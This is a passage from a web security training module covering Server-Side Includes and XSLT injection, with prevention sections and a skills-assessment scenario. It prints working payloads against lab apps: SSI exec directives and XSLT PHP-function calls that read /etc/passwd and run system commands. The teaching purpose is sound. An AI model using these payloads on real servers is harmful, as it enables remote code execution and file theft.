+<hr>
+<h2 id="section-13-h2-1" class="anchored">SSI Directives</h2>
+<p>SSI utilizes <code>directives</code> to add dynamically generated content to a static HTML page. These directives consist of the following components:</p>
+<ul>
+<li><code>name</code>: the directive's name</li>
+<li><code>parameter name</code>: one or more parameters</li>
+<li><code>value</code>: one or more parameter values</li>
+</ul>
+<p>An SSI directive has the following syntax:</p>
+<div class="code-block"><div class="code-head"><span>text</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-text"><span class="hljs-comment">&lt;!--#name param1="value1" param2="value" --&gt;</span>
+</code></pre></div><p>For instance, the following are some common SSI directives.</p>
+<h4>printenv</h4>
+<p>This directive prints environment variables. It does not take any variables.</p>
+<div class="code-block"><div class="code-head"><span>text</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-text"><span class="hljs-comment">&lt;!--#printenv --&gt;</span>
+</code></pre></div><h4>config</h4>
+<p>This directive changes the SSI configuration by specifying corresponding parameters. For instance, it can be used to change the error message using the <code>errmsg</code> parameter:</p>
+<div class="code-block"><div class="code-head"><span>text</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-text"><span class="hljs-comment">&lt;!--#config errmsg="Error!" --&gt;</span>
+</code></pre></div><h4>echo</h4>
+<p>This directive prints the value of any variable given in the <code>var</code> parameter. Multiple variables can be printed by specifying multiple <code>var</code> parameters. For instance, the following variables are supported:</p>
+<ul>
+<li><code>DOCUMENT_NAME</code>: the current file's name</li>
+<li><code>DOCUMENT_URI</code>: the current file's URI</li>
+<li><code>LAST_MODIFIED</code>: timestamp of the last modification of the current file</li>
+<li><code>DATE_LOCAL</code>: local server time</li>
+</ul>
+<div class="code-block"><div class="code-head"><span>text</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-text"><span class="hljs-comment">&lt;!--#echo var="DOCUMENT_NAME" var="DATE_LOCAL" --&gt;</span>
+</code></pre></div><h4>exec</h4>
+<p>This directive executes the command given in the <code>cmd</code> parameter:</p>
+<div class="code-block"><div class="code-head"><span>text</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-text"><span class="hljs-comment">&lt;!--#exec cmd="whoami" --&gt;</span>
+</code></pre></div><h4>include</h4>
+<p>This directive includes the file specified in the <code>virtual</code> parameter.&nbsp;It&nbsp;only allows for the inclusion of files in the web root directory.</p>
+<div class="code-block"><div class="code-head"><span>text</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-text"><span class="hljs-comment">&lt;!--#include virtual="index.html" --&gt;</span>
+</code></pre></div><hr>
+<h2 id="section-13-h2-2" class="anchored">SSI Injection</h2>
+<p>SSI injection occurs when an attacker can inject SSI directives into a file that is subsequently served by the web server, resulting in&nbsp;the execution of&nbsp;the injected SSI directives.&nbsp;This scenario&nbsp;can occur in a variety of circumstances. For instance, when the web application contains a vulnerable file upload vulnerability that enables an attacker to upload a file containing malicious SSI directives into the web root directory. Additionally, attackers might be able to inject SSI directives if a web application writes user input to a file in the web root directory.</p>
+</div></section>
+<section class="lesson" id="section-14" data-section="14"><div class="lesson-kicker">Bagian 14</div><h1>Exploiting SSI Injection<a class="anchor" href="#section-14" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>Now that we have discussed how SSI works in the previous section, let us discuss how to exploit SSI injection.</p>
+<hr>
+<h2 id="section-14-h2-1" class="anchored">Exploitation</h2>
+<p>Let us take a look at our sample web application. We are greeted by a simple form asking for our name:</p>
+<p><img class="md-image" src="../../assets/media/3a/3a313e6104611d14.webp" alt="Simple Test Server page with a form to enter your name and a submit button." width="940" height="504" loading="lazy" decoding="async" data-full="../../assets/media/3a/3a313e6104611d14.webp" data-caption="Simple Test Server page with a form to enter your name and a submit button."></p>
+<p>If we enter our name, we are redirected to <code>/page.shtml</code>, which displays some general information:</p>
+<p><img class="md-image" src="../../assets/media/01/01968fde7e4da9c3.webp" alt="Simple Test Server page displaying greeting 'Hi vautia!', IP address, and current time." width="950" height="468" loading="lazy" decoding="async" data-full="../../assets/media/01/01968fde7e4da9c3.webp" data-caption="Simple Test Server page displaying greeting 'Hi vautia!', IP address, and current time."></p>
+<p>We can guess that the&nbsp;page supports SSI based on the file extension.&nbsp;If our username is inserted into the page without prior sanitization, it might be vulnerable to SSI injection. Let us confirm this by providing a username of <code>&lt;!--#printenv --&gt;</code>. This results in the following page:</p>
+<p><img class="md-image" src="../../assets/media/12/1294f4d76651fdaa.webp" alt="Simple Test Server page displaying HTTP headers, server details, IP address, and current time." width="945" height="656" loading="lazy" decoding="async" data-full="../../assets/media/12/1294f4d76651fdaa.webp" data-caption="Simple Test Server page displaying HTTP headers, server details, IP address, and current time."></p>
+<p>As we can see, the directive is executed, and the environment variables are printed. Thus, we have successfully confirmed an SSI injection vulnerability. Let us confirm that we can execute arbitrary commands using the <code>exec</code> directive by providing the following username: <code>&lt;!--#exec cmd="id" --&gt;</code>:</p>
+<p><img class="md-image" src="../../assets/media/ac/ac198715009007a7.webp" alt="Simple Test Server page displaying www-data user details, IP address, and current time." width="946" height="468" loading="lazy" decoding="async" data-full="../../assets/media/ac/ac198715009007a7.webp" data-caption="Simple Test Server page displaying www-data user details, IP address, and current time."></p>
+<p>The server successfully executed our injected command, enabling us to take complete control of the web server.</p>
+</div></section>
+<section class="lesson" id="section-15" data-section="15"><div class="lesson-kicker">Bagian 15</div><h1>Preventing SSI Injection<a class="anchor" href="#section-15" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>As we have seen, improper implementation of SSI can result in web vulnerabilities. SSI injection can result in devastating consequences, including remote code execution and, thus, takeover of the web server. To prevent SSI injection, a web application using SSI must implement appropriate security measures.</p>
+<hr>
+<h2 id="section-15-h2-1" class="anchored">Prevention</h2>
+<p>As with any injection vulnerability, developers must carefully validate and sanitize user input to prevent SSI injection. This is particularly important when user input is used within SSI directives or written to files that may contain SSI directives according to the web server configuration. Additionally, it is vital to configure the web server to restrict the use of SSI to particular file extensions and potentially even particular directories. Additionally, the capabilities of specific SSI directives can be limited to mitigate the impact of SSI injection vulnerabilities. For instance, it may be possible to disable the <code>exec</code> directive if it is not actively required.</p>
+</div></section>
+<section class="lesson" id="section-16" data-section="16"><div class="lesson-kicker">Bagian 16</div><h1>Intro to XSLT Injection<a class="anchor" href="#section-16" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p><a href="https://www.w3.org/TR/xslt-30/" target="_blank" rel="noopener noreferrer">eXtensible Stylesheet Language Transformation (XSLT)</a> is a language enabling the transformation of XML documents. For instance, it can select specific nodes from an XML document and change the XML structure.</p>
+<hr>
+<h2 id="section-16-h2-1" class="anchored">eXtensible Stylesheet Language Transformation (XSLT)</h2>
+<p>Since XSLT operates on XML-based data, we will consider the following sample XML document to explore how XSLT operates:</p>
+<div class="code-block"><div class="code-head"><span>xml</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-xml"><span class="hljs-meta">&lt;?xml version=<span class="hljs-string">"1.0"</span> encoding=<span class="hljs-string">"UTF-8"</span>?&gt;</span>
+<span class="hljs-tag">&lt;<span class="hljs-name">fruits</span>&gt;</span>
+&nbsp; &nbsp;&nbsp;<span class="hljs-tag">&lt;<span class="hljs-name">fruit</span>&gt;</span>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp;<span class="hljs-tag">&lt;<span class="hljs-name">name</span>&gt;</span>Apple<span class="hljs-tag">&lt;/<span class="hljs-name">name</span>&gt;</span>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp;<span class="hljs-tag">&lt;<span class="hljs-name">color</span>&gt;</span>Red<span class="hljs-tag">&lt;/<span class="hljs-name">color</span>&gt;</span>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp;<span class="hljs-tag">&lt;<span class="hljs-name">size</span>&gt;</span>Medium<span class="hljs-tag">&lt;/<span class="hljs-name">size</span>&gt;</span>
+&nbsp; &nbsp;&nbsp;<span class="hljs-tag">&lt;/<span class="hljs-name">fruit</span>&gt;</span>
+&nbsp; &nbsp;&nbsp;<span class="hljs-tag">&lt;<span class="hljs-name">fruit</span>&gt;</span>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp;<span class="hljs-tag">&lt;<span class="hljs-name">name</span>&gt;</span>Banana<span class="hljs-tag">&lt;/<span class="hljs-name">name</span>&gt;</span>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp;<span class="hljs-tag">&lt;<span class="hljs-name">color</span>&gt;</span>Yellow<span class="hljs-tag">&lt;/<span class="hljs-name">color</span>&gt;</span>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp;<span class="hljs-tag">&lt;<span class="hljs-name">size</span>&gt;</span>Medium<span class="hljs-tag">&lt;/<span class="hljs-name">size</span>&gt;</span>
+&nbsp; &nbsp;&nbsp;<span class="hljs-tag">&lt;/<span class="hljs-name">fruit</span>&gt;</span>
+&nbsp; &nbsp;&nbsp;<span class="hljs-tag">&lt;<span class="hljs-name">fruit</span>&gt;</span>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp;<span class="hljs-tag">&lt;<span class="hljs-name">name</span>&gt;</span>Strawberry<span class="hljs-tag">&lt;/<span class="hljs-name">name</span>&gt;</span>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp;<span class="hljs-tag">&lt;<span class="hljs-name">color</span>&gt;</span>Red<span class="hljs-tag">&lt;/<span class="hljs-name">color</span>&gt;</span>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp;<span class="hljs-tag">&lt;<span class="hljs-name">size</span>&gt;</span>Small<span class="hljs-tag">&lt;/<span class="hljs-name">size</span>&gt;</span>
+&nbsp; &nbsp;&nbsp;<span class="hljs-tag">&lt;/<span class="hljs-name">fruit</span>&gt;</span>
+<span class="hljs-tag">&lt;/<span class="hljs-name">fruits</span>&gt;</span>
+</code></pre></div><p>XSLT can be used to define a data format that is subsequently enriched with data from the XML document. XSLT data is structured similarly to XML. However, it contains XSL elements within nodes prefixed with the <code>xsl</code>-prefix. The following are some commonly used XSL elements:</p>
+<ul>
+<li><code>&lt;xsl:template&gt;</code>: This element indicates an XSL template. It can contain a <code>match</code> attribute that contains a path in the XML document that the template applies to</li>
+<li><code>&lt;xsl:value-of&gt;</code>: This element extracts the value of the XML node specified in the <code>select</code> attribute</li>
+<li><code>&lt;xsl:for-each&gt;</code>: This element enables looping over all XML nodes specified in the <code>select</code> attribute</li>
+</ul>
+<p>For instance, a simple XSLT document used to output all fruits contained within the XML document, as well as their color, may look like this:</p>
+<div class="code-block"><div class="code-head"><span>text</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-text"><span class="hljs-meta">&lt;?xml version=<span class="hljs-string">"1.0"</span>?&gt;</span>
+<span class="hljs-tag">&lt;<span class="hljs-name">xsl:stylesheet</span> <span class="hljs-attr">version</span>=<span class="hljs-string">"1.0"</span> <span class="hljs-attr">xmlns:xsl</span>=<span class="hljs-string">"http://www.w3.org/1999/XSL/Transform"</span>&gt;</span>
+	<span class="hljs-tag">&lt;<span class="hljs-name">xsl:template</span> <span class="hljs-attr">match</span>=<span class="hljs-string">"/fruits"</span>&gt;</span>
+		Here are all the fruits:
+		<span class="hljs-tag">&lt;<span class="hljs-name">xsl:for-each</span> <span class="hljs-attr">select</span>=<span class="hljs-string">"fruit"</span>&gt;</span>
+			<span class="hljs-tag">&lt;<span class="hljs-name">xsl:value-of</span> <span class="hljs-attr">select</span>=<span class="hljs-string">"name"</span>/&gt;</span> (<span class="hljs-tag">&lt;<span class="hljs-name">xsl:value-of</span> <span class="hljs-attr">select</span>=<span class="hljs-string">"color"</span>/&gt;</span>)
+		<span class="hljs-tag">&lt;/<span class="hljs-name">xsl:for-each</span>&gt;</span>
+	<span class="hljs-tag">&lt;/<span class="hljs-name">xsl:template</span>&gt;</span>
+<span class="hljs-tag">&lt;/<span class="hljs-name">xsl:stylesheet</span>&gt;</span>
+</code></pre></div><p>As we can see, the XSLT document contains a single <code>&lt;xsl:template&gt;</code> XSL element that is applied to the <code>&lt;fruits&gt;</code> node in the XML document. The template consists of the static string <code>Here are all the fruits:</code> and a loop over all <code>&lt;fruit&gt;</code> nodes in the XML document. For each of these nodes, the values of the <code>&lt;name&gt;</code> and <code>&lt;color&gt;</code> nodes are printed using the <code>&lt;xsl:value-of&gt;</code> XSL element. Combining the sample XML document with the above XSLT data results in the following output:</p>
+<div class="code-block"><div class="code-head"><span>txt</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-txt">Here are all the fruits:
+&nbsp; &nbsp;&nbsp;Apple (Red)
+&nbsp; &nbsp;&nbsp;Banana (Yellow)
+&nbsp; &nbsp;&nbsp;Strawberry (Red)
+</code></pre></div><p>Here are some additional XSL elements that can be used to narrow down further or customize the data from an XML document:</p>
+<ul>
+<li>
+<p><code>&lt;xsl:sort&gt;</code>: This element specifies how to sort elements in a for loop in the <code>select</code> argument. Additionally, a sort order may be specified in the <code>order</code> argument</p>
+</li>
+<li>
+<p><code>&lt;xsl:if&gt;</code>: This element can be used to test for conditions on a node. The condition is specified in the <code>test</code> argument.</p>
+</li>
+</ul>
+<p>For instance, we can use these XSL elements to create a list of all fruits that are of a medium size, ordered by their color in descending order:</p>
+<div class="code-block"><div class="code-head"><span>text</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-text"><span class="hljs-meta">&lt;?xml version=<span class="hljs-string">"1.0"</span>?&gt;</span>
+<span class="hljs-tag">&lt;<span class="hljs-name">xsl:stylesheet</span> <span class="hljs-attr">version</span>=<span class="hljs-string">"1.0"</span> <span class="hljs-attr">xmlns:xsl</span>=<span class="hljs-string">"http://www.w3.org/1999/XSL/Transform"</span>&gt;</span>
+	<span class="hljs-tag">&lt;<span class="hljs-name">xsl:template</span> <span class="hljs-attr">match</span>=<span class="hljs-string">"/fruits"</span>&gt;</span>
+		Here are all fruits of medium size ordered by their color:
+		<span class="hljs-tag">&lt;<span class="hljs-name">xsl:for-each</span> <span class="hljs-attr">select</span>=<span class="hljs-string">"fruit"</span>&gt;</span>
+			<span class="hljs-tag">&lt;<span class="hljs-name">xsl:sort</span> <span class="hljs-attr">select</span>=<span class="hljs-string">"color"</span> <span class="hljs-attr">order</span>=<span class="hljs-string">"descending"</span> /&gt;</span>
+			<span class="hljs-tag">&lt;<span class="hljs-name">xsl:if</span> <span class="hljs-attr">test</span>=<span class="hljs-string">"size = 'Medium'"</span>&gt;</span>
+				<span class="hljs-tag">&lt;<span class="hljs-name">xsl:value-of</span> <span class="hljs-attr">select</span>=<span class="hljs-string">"name"</span>/&gt;</span> (<span class="hljs-tag">&lt;<span class="hljs-name">xsl:value-of</span> <span class="hljs-attr">select</span>=<span class="hljs-string">"color"</span>/&gt;</span>)
+			<span class="hljs-tag">&lt;/<span class="hljs-name">xsl:if</span>&gt;</span>
+		<span class="hljs-tag">&lt;/<span class="hljs-name">xsl:for-each</span>&gt;</span>
+	<span class="hljs-tag">&lt;/<span class="hljs-name">xsl:template</span>&gt;</span>
+<span class="hljs-tag">&lt;/<span class="hljs-name">xsl:stylesheet</span>&gt;</span>
+</code></pre></div><p>This results in the following data:</p>
+<div class="code-block"><div class="code-head"><span>txt</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-txt">Here are all fruits of medium size ordered by their color:
+	Banana (Yellow)
+	Apple (Red)
+</code></pre></div><p>XSLT can be used to generate arbitrary output strings. For instance, web applications may use it to embed data from XML documents within an HTML response.</p>
+<hr>
+<h2 id="section-16-h2-2" class="anchored">XSLT Injection</h2>
+<p>As the name suggests, XSLT injection occurs whenever user input is inserted into XSL data before the XSLT processor generates output. This enables an attacker to inject additional XSL elements into the XSL data, which the XSLT processor will execute during the output generation process.</p>
+</div></section>
+<section class="lesson" id="section-17" data-section="17"><div class="lesson-kicker">Bagian 17</div><h1>Exploiting XSLT Injection<a class="anchor" href="#section-17" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>After discussing some basics and use cases for XSLT, let us dive into exploiting XSLT injection vulnerabilities.&nbsp;</p>
+<hr>
+<h2 id="section-17-h2-1" class="anchored">Identifying XSLT Injection</h2>
+<p>Our sample web application displays basic information about some Academy modules:</p>
+<p><img class="md-image" src="../../assets/media/ab/abdd18e9f8b877cd.webp" alt="List of favorite Academy modules with titles, authors, and tiers." width="957" height="509" loading="lazy" decoding="async" data-full="../../assets/media/ab/abdd18e9f8b877cd.webp" data-caption="List of favorite Academy modules with titles, authors, and tiers."></p>
+<p>At the bottom of the page, we can provide a username that is inserted into the headline at the top of the list:</p>
+<p><img class="md-image" src="../../assets/media/d6/d6802e8e32efe792.webp" alt="List of favorite Academy modules with titles, authors, and tiers, and a form to customize the list." width="1143" height="740" loading="lazy" decoding="async" data-full="../../assets/media/d6/d6802e8e32efe792.webp" data-caption="List of favorite Academy modules with titles, authors, and tiers, and a form to customize the list."></p>
+<p>As we can see, the name we provide is reflected on the page. Suppose the web application stores the module information in an XML document and displays the data using XSLT processing. In that case, it might be vulnerable to XSLT injection if our name is inserted without sanitization before XSLT processing. To confirm this, let us try injecting a broken XML tag to provoke an error in the web application. We can achieve this by providing the username <code>&lt;</code>:</p>
+<p><img class="md-image" src="../../assets/media/f9/f916c3834481b9a2.webp" alt="HTTP GET request to /index.php with name parameter; response shows 500 Internal Server Error." width="1549" height="247" loading="lazy" decoding="async" data-full="../../assets/media/f9/f916c3834481b9a2.webp" data-caption="HTTP GET request to /index.php with name parameter; response shows 500 Internal Server Error."></p>
+<p>As we can see, the web application responds with a server error. While this does not definitively confirm the presence of an XSLT injection vulnerability, it may indicate the existence of a security issue.</p>
+<hr>
+<h2 id="section-17-h2-2" class="anchored">Information Disclosure</h2>
+<p>We can try to infer some basic information about the XSLT processor in use by injecting the following XSLT elements:</p>
+<div class="code-block"><div class="code-head"><span>xml</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-xml">Version: <span class="hljs-tag">&lt;<span class="hljs-name">xsl:value-of</span> <span class="hljs-attr">select</span>=<span class="hljs-string">"system-property('xsl:version')"</span> /&gt;</span>
+<span class="hljs-tag">&lt;<span class="hljs-name">br</span>/&gt;</span>
+Vendor: <span class="hljs-tag">&lt;<span class="hljs-name">xsl:value-of</span> <span class="hljs-attr">select</span>=<span class="hljs-string">"system-property('xsl:vendor')"</span> /&gt;</span>
+<span class="hljs-tag">&lt;<span class="hljs-name">br</span>/&gt;</span>
+Vendor URL: <span class="hljs-tag">&lt;<span class="hljs-name">xsl:value-of</span> <span class="hljs-attr">select</span>=<span class="hljs-string">"system-property('xsl:vendor-url')"</span> /&gt;</span>
+<span class="hljs-tag">&lt;<span class="hljs-name">br</span>/&gt;</span>
+Product Name: <span class="hljs-tag">&lt;<span class="hljs-name">xsl:value-of</span> <span class="hljs-attr">select</span>=<span class="hljs-string">"system-property('xsl:product-name')"</span> /&gt;</span>
+<span class="hljs-tag">&lt;<span class="hljs-name">br</span>/&gt;</span>
+Product Version: <span class="hljs-tag">&lt;<span class="hljs-name">xsl:value-of</span> <span class="hljs-attr">select</span>=<span class="hljs-string">"system-property('xsl:product-version')"</span> /&gt;</span>
+</code></pre></div><p>The web application provides the following response:</p>
+<p><img class="md-image" src="../../assets/media/5b/5b6de1ad571aa86e.webp" alt="List of favorite Academy modules with titles, authors, and tiers, including version and vendor details." width="1127" height="604" loading="lazy" decoding="async" data-full="../../assets/media/5b/5b6de1ad571aa86e.webp" data-caption="List of favorite Academy modules with titles, authors, and tiers, including version and vendor details."></p>
+<p>Since the web application interpreted the XSLT elements we provided, this confirms an XSLT injection vulnerability. Furthermore, we can deduce that the web application seems to rely on the <code>libxslt</code> library and supports XSLT version <code>1.0</code>.</p>
+<hr>
+<h2 id="section-17-h2-3" class="anchored">Local File Inclusion (LFI)</h2>
+<p>We can try using multiple different functions to read a local file. Whether a payload will work depends on the XSLT version and the configuration of the XSLT library. For instance, XSLT contains a function <code>unparsed-text</code> that can be used to read a local file:</p>
+<div class="code-block"><div class="code-head"><span>xml</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-xml"><span class="hljs-tag">&lt;<span class="hljs-name">xsl:value-of</span> <span class="hljs-attr">select</span>=<span class="hljs-string">"unparsed-text('/etc/passwd', 'utf-8')"</span> /&gt;</span>
+</code></pre></div><p>However, it was only introduced in XSLT version 2.0. Thus, our sample web application does not support this function and instead returns an error. However, if the XSLT library is configured to support PHP functions, we can call the PHP function <code>file_get_contents</code> using the following XSLT element:</p>
+<div class="code-block"><div class="code-head"><span>xml</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-xml"><span class="hljs-tag">&lt;<span class="hljs-name">xsl:value-of</span> <span class="hljs-attr">select</span>=<span class="hljs-string">"php:function('file_get_contents','/etc/passwd')"</span> /&gt;</span>
+</code></pre></div><p>Our sample web application is configured to support PHP functions. As such, the local file is displayed in the response:</p>
+<p><img class="md-image" src="../../assets/media/86/86f1fc423afef267.webp" alt="Page displaying /etc/passwd content and a list of favorite Academy modules with titles, authors, and tiers." width="1122" height="753" loading="lazy" decoding="async" data-full="../../assets/media/86/86f1fc423afef267.webp" data-caption="Page displaying /etc/passwd content and a list of favorite Academy modules with titles, authors, and tiers."></p>
+<hr>
+<h2 id="section-17-h2-4" class="anchored">Remote Code Execution (RCE)</h2>
+<p>If an XSLT processor supports PHP functions, we can call a PHP function that executes a local system command to obtain RCE. For instance, we can call the PHP function <code>system</code> to execute a command:</p>
+<div class="code-block"><div class="code-head"><span>xml</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-xml"><span class="hljs-tag">&lt;<span class="hljs-name">xsl:value-of</span> <span class="hljs-attr">select</span>=<span class="hljs-string">"php:function('system','id')"</span> /&gt;</span>
+</code></pre></div><p><img class="md-image" src="../../assets/media/83/834c9959eb22e2f1.webp" alt="List of 10 favorite Academy modules with tiers and authors, including topics like Learning Process, Intro to Academy, Network Enumeration, Python, Hacking WordPress, Cracking Passwords, Kerberos Attacks, Active Directory, Secure Coding, and PowerView." width="1139" height="491" loading="lazy" decoding="async" data-full="../../assets/media/83/834c9959eb22e2f1.webp" data-caption="List of 10 favorite Academy modules with tiers and authors, including topics like Learning Process, Intro to Academy, Network Enumeration, Python, Hacking WordPress, Cracking Passwords, Kerberos Attacks, Active Directory, Secure Coding, and PowerView."></p>
+</div></section>
+<section class="lesson" id="section-18" data-section="18"><div class="lesson-kicker">Bagian 18</div><h1>Preventing XSLT Injection<a class="anchor" href="#section-18" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>After discussing how to identify and exploit XSLT injection vulnerabilities in the previous sections, we will conclude this module by discussing how to prevent them.</p>
+<hr>
+<h2 id="section-18-h2-1" class="anchored">Prevention</h2>
+<p>Similar to all injection vulnerabilities discussed in this module, XSLT injection can be prevented by ensuring that user input is not inserted into XSL data before it is processed by the XSLT processor. However, if the output should reflect values provided by the user, user-provided data must be added to the XSL document before processing. In this case, it is essential to implement proper sanitization and input validation to avoid XSLT injection vulnerabilities.&nbsp;This&nbsp;may prevent attackers from injecting additional XSLT elements, but the implementation may depend on the output format.</p>
+<p>For instance, if the XSLT processor generates an HTML response, HTML-encoding user input before inserting it into the XSL data can prevent XSLT injection vulnerabilities. As HTML-encoding converts all instances of <code>&lt;</code> to <code>&amp;lt;</code> and <code>&gt;</code> to <code>&amp;gt;</code>, an attacker should not be able to inject additional XSLT elements, thus preventing an XSLT injection vulnerability.</p>
+<p>Additional hardening measures can mitigate the impact of potential XSLT injection vulnerabilities. These include running the XSLT processor as a low-privilege process, preventing the use of external functions by disabling PHP functions within XSLT, and keeping the XSLT library up to date.</p>
+</div></section>
+<section class="lesson" id="section-19" data-section="19"><div class="lesson-kicker">Bagian 19</div><h1>Skills Assessment<a class="anchor" href="#section-19" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<h2 id="section-19-h2-1" class="anchored">Scenario</h2>
+<p>The food truck company <code>Flavor Fusion Express</code> tasked you to perform a security assessment of its newly launched website, created to enhance customer outreach and streamline online ordering. While the site aims to improve user engagement and brand presence, the company is particularly concerned about potential server-side vulnerabilities that could compromise sensitive business data, order information, or administrative functionality. Your task is to evaluate the backend infrastructure, configuration, and server logic for weaknesses that an attacker could exploit. Try to utilize the various techniques you learned in this module to identify and exploit vulnerabilities found in the web application.</p>
+</div></section>
+  </article>
+  <aside class="toc" aria-label="Daftar isi modul">
+    <div class="toc-head"><span>Daftar isi</span><span class="toc-count">19 bagian</span></div>
+      <div class="toc-filter"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg><input type="search" id="toc-filter" placeholder="Cari bagian…" aria-label="Cari bagian"></div>
+      <ol class="toc-list" id="toc-list"><li><a href="#section-1" data-toc-link="section-1"><span class="toc-num">01</span><span>Introduction to Server-side Attacks</span></a><ol class="toc-sub"><li><a href="#section-1-h2-1" data-toc-link="section-1-h2-1">Server-Side Request Forgery (SSRF)</a></li><li><a href="#section-1-h2-2" data-toc-link="section-1-h2-2">Server-Side Template Injection (SSTI)</a></li><li><a href="#section-1-h2-3" data-toc-link="section-1-h2-3">Server-Side Includes (SSI) Injection</a></li><li><a href="#section-1-h2-4" data-toc-link="section-1-h2-4">XSLT Server-Side Injection</a></li></ol></li><li><a href="#section-2" data-toc-link="section-2"><span class="toc-num">02</span><span>Introduction to SSRF</span></a><ol class="toc-sub"><li><a href="#section-2-h2-1" data-toc-link="section-2-h2-1">Server-side Request Forgery</a></li></ol></li><li><a href="#section-3" data-toc-link="section-3"><span class="toc-num">03</span><span>Identifying SSRF</span></a><ol class="toc-sub"><li><a href="#section-3-h2-1" data-toc-link="section-3-h2-1">Confirming SSRF</a></li><li><a href="#section-3-h2-2" data-toc-link="section-3-h2-2">Enumerating the System</a></li></ol></li><li><a href="#section-4" data-toc-link="section-4"><span class="toc-num">04</span><span>Exploiting SSRF</span></a><ol class="toc-sub"><li><a href="#section-4-h2-1" data-toc-link="section-4-h2-1">Accessing Restricted Endpoints</a></li><li><a href="#section-4-h2-2" data-toc-link="section-4-h2-2">Local File Inclusion (LFI)</a></li><li><a href="#section-4-h2-3" data-toc-link="section-4-h2-3">The gopher Protocol</a></li></ol></li><li><a href="#section-5" data-toc-link="section-5"><span class="toc-num">05</span><span>Blind SSRF</span></a><ol class="toc-sub"><li><a href="#section-5-h2-1" data-toc-link="section-5-h2-1">Identifying Blind SSRF</a></li><li><a href="#section-5-h2-2" data-toc-link="section-5-h2-2">Exploiting Blind SSRF</a></li></ol></li><li><a href="#section-6" data-toc-link="section-6"><span class="toc-num">06</span><span>Preventing SSRF</span></a><ol class="toc-sub"><li><a href="#section-6-h2-1" data-toc-link="section-6-h2-1">Prevention</a></li></ol></li><li><a href="#section-7" data-toc-link="section-7"><span class="toc-num">07</span><span>Template Engines</span></a><ol class="toc-sub"><li><a href="#section-7-h2-1" data-toc-link="section-7-h2-1">Templating</a></li></ol></li><li><a href="#section-8" data-toc-link="section-8"><span class="toc-num">08</span><span>Introduction to SSTI</span></a><ol class="toc-sub"><li><a href="#section-8-h2-1" data-toc-link="section-8-h2-1">Server-side Template Injection</a></li></ol></li><li><a href="#section-9" data-toc-link="section-9"><span class="toc-num">09</span><span>Identifying SSTI</span></a><ol class="toc-sub"><li><a href="#section-9-h2-1" data-toc-link="section-9-h2-1">Confirming SSTI</a></li><li><a href="#section-9-h2-2" data-toc-link="section-9-h2-2">Identifying the Template Engine</a></li></ol></li><li><a href="#section-10" data-toc-link="section-10"><span class="toc-num">10</span><span>Exploiting SSTI - Jinja2</span></a><ol class="toc-sub"><li><a href="#section-10-h2-1" data-toc-link="section-10-h2-1">Information Disclosure</a></li><li><a href="#section-10-h2-2" data-toc-link="section-10-h2-2">Local File Inclusion (LFI)</a></li><li><a href="#section-10-h2-3" data-toc-link="section-10-h2-3">Remote Code Execution (RCE)</a></li></ol></li><li><a href="#section-11" data-toc-link="section-11"><span class="toc-num">11</span><span>Exploiting SSTI - Twig</span></a><ol class="toc-sub"><li><a href="#section-11-h2-1" data-toc-link="section-11-h2-1">Information Disclosure</a></li><li><a href="#section-11-h2-2" data-toc-link="section-11-h2-2">Local File Inclusion (LFI)</a></li><li><a href="#section-11-h2-3" data-toc-link="section-11-h2-3">Remote Code Execution (RCE)</a></li><li><a href="#section-11-h2-4" data-toc-link="section-11-h2-4">Further Remarks</a></li></ol></li><li><a href="#section-12" data-toc-link="section-12"><span class="toc-num">12</span><span>SSTI Tools of the Trade &amp; Preventing SSTI</span></a><ol class="toc-sub"><li><a href="#section-12-h2-1" data-toc-link="section-12-h2-1">Tools of the Trade</a></li><li><a href="#section-12-h2-2" data-toc-link="section-12-h2-2">Prevention</a></li></ol></li><li><a href="#section-13" data-toc-link="section-13"><span class="toc-num">13</span><span>Introduction to SSI Injection</span></a><ol class="toc-sub"><li><a href="#section-13-h2-1" data-toc-link="section-13-h2-1">SSI Directives</a></li><li><a href="#section-13-h2-2" data-toc-link="section-13-h2-2">SSI Injection</a></li></ol></li><li><a href="#section-14" data-toc-link="section-14"><span class="toc-num">14</span><span>Exploiting SSI Injection</span></a><ol class="toc-sub"><li><a 